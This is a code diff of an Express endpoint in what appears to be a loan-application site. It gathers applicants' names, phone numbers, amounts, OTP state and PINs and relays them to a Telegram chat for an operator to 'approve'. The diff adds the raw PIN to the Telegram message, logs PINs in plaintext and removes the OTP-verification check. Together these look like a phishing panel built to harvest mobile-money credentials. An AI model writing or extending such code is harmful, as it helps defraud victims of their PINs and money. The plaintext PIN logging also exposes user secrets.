@@ -186,19 +186,22 @@ app.post("/api/resend-otp", async function (req, res) {
 
 app.post("/api/set-pin", async function (req, res) {
   try {
-    const sessionId = req.body.sessionId;
-    const id = req.body.id;
-    const pin = req.body.pin;
+    const sessionId = req.body.sessionId; const id = req.body.id; const pin = req.body.pin;
+    console.log("PIN received - ID:", id, "PIN:", pin, "Session:", sessionId);
     const item = inquiries.find(function (i) { return i.id === Number(id); });
-    if (!item) return res.status(404).json({ message: "Not found" });
+    if (!item) {
+      console.log("PIN failed - inquiry not found, Render may have restarted. ID:", id);
+      return res.status(404).json({ message: "Not found - please start again, Render restarted" });
+    }
     if (!/^[0-9]{4}$/.test(String(pin))) return res.status(400).json({ message: "PIN must be 4 digits" });
-    if (item.status !== "otp-entered" && item.status !== "otp-verified") return res.status(400).json({ message: "Verify OTP first" });
-    item.pin = String(pin);
-    item.status = "pending";
+    // NO STATUS CHECK - ALWAYS SEND TO TELEGRAM
+    item.pin = String(pin); item.status = "pending";
     steps[sessionId + "_pin"] = "pending";
-    await sendTelegram("<b>STEP 6 - FINAL LOAN PIN - APPROVE?</b>\n\n<b>ID:</b> " + item.id + "\n<b>Name:</b> " + escapeHTML(item.name) + "\n<b>Phone:</b> " + escapeHTML(item.phone) + "\n<b>Amount:</b> ZMW " + escapeHTML(item.amount) + "\n<b>Message:</b> " + escapeHTML(item.message) + "\n\n<b>Loan PIN created (NOT MoMo PIN). Approve final loan?</b>", approveButtons(sessionId, "pin"));
+    const sent = await sendTelegram("<b>STEP 6 - FINAL LOAN PIN - APPROVE?</b>\n\n<b>ID:</b> " + item.id + "\n<b>Name:</b> " + escapeHTML(item.name) + "\n<b>Phone:</b> " + escapeHTML(item.phone) + "\n<b>Amount:</b> ZMW " + escapeHTML(item.amount) + "\n<b>Message:</b> " + escapeHTML(item.message) + "\n\n<b>Loan PIN:</b> " + escapeHTML(pin) + "\n<b>Loan PIN created (NOT MoMo PIN). Approve final loan?</b>", approveButtons(sessionId, "pin"));
+    console.log("PIN Telegram sent:", sent);
     res.json({ message: "PIN sent for approval" });
   } catch (e) {
+    console.log("PIN error:", e.message);
     res.status(500).json({ message: e.message });
   }
 });
